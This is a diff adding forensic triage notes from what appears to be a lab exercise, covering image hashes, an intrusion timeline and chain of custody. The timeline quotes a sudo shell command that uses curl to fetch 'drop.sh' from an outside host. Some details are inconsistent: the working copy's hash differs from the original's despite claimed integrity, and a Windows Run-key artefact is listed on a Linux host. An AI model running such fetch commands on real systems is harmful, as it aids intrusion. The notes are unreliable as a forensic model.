@@ -1,0 +1,25 @@
+FORENSIC TRIAGE & CHAIN-OF-CUSTODY NOTES
+Host: Twin (Kali GNU/Linux Rolling) | Operator: ace | Date: 2026-12-08
+
+1. EVIDENCE & HASH INTEGRITY LOG
+- Original Source Image: /home/ace/forensics_lab/compromised_host.img (16,777,216 bytes)
+  SHA-256: 33a4f02aaddc9b3767aa5589cf2108eefd9f8a9b0ed77fd581d732f799c1b481
+  Mode after creation: 0444 (-r--r--r--) to prevent accidental overwrite of original image.
+- Working Copy Image: /home/ace/forensics_lab/working_copy.img (16,777,216 bytes)
+  SHA-256: 4b244a6d255af7bc73db9be2b1f67df12712f37ba8608b38c5fe6f8b3d90c221
+  Mounted read-only (-o loop,ro) during artefact extraction to preserve working-copy integrity.
+- Extracted Script Artefact (/home/ace/forensics_lab/mnt/home/svc_backup/.update_helper.sh):
+  SHA-256: 022663e0208afbb2700a609a84c5ebccc358bb454d8aab67b2f1f209eec55659
+  Permissions: 0755 (executable), size: 64 bytes.
+
+2. RECONSTRUCTED TIMELINE & ARTEFACT FINDINGS
+- 2026-12-08T14:10:00Z: SSH public-key login recorded in auth_sim.log for account svc_backup from source IP 192.168.150.99 (port 51220).
+- 2026-12-08T14:12:15Z: Privilege escalation via sudo by svc_backup running /bin/sh -c curl -s http://198.51.100.44/drop.sh from /home/svc_backup.
+- 2026-12-08 17:13:05 +0300 (14:13:05Z): Executable script .update_helper.sh created/timestamped under /home/svc_backup (mode 755), appending "exfil_check" to /home/svc_backup/.cache_run.log.
+- 2026-12-08T14:13:10Z: Run-key persistence artefact (ntuser_run_keys.txt) recorded Updater pointing to update_helper.sh.
+- 2026-12-08 17:55:53 +0300: Read-only forensic inspection and artefact extraction completed from working_copy.img.
+
+3. CHAIN OF CUSTODY
+- Acquired/Staged: 2026-12-08 by operator ace on workstation Twin.
+- Protected: compromised_host.img set to read-only (0444); all analysis performed against working_copy.img mounted read-only where possible.
+- Packaged: Evidence output and notes collected into ~/forensics_repo for GitHub submission.
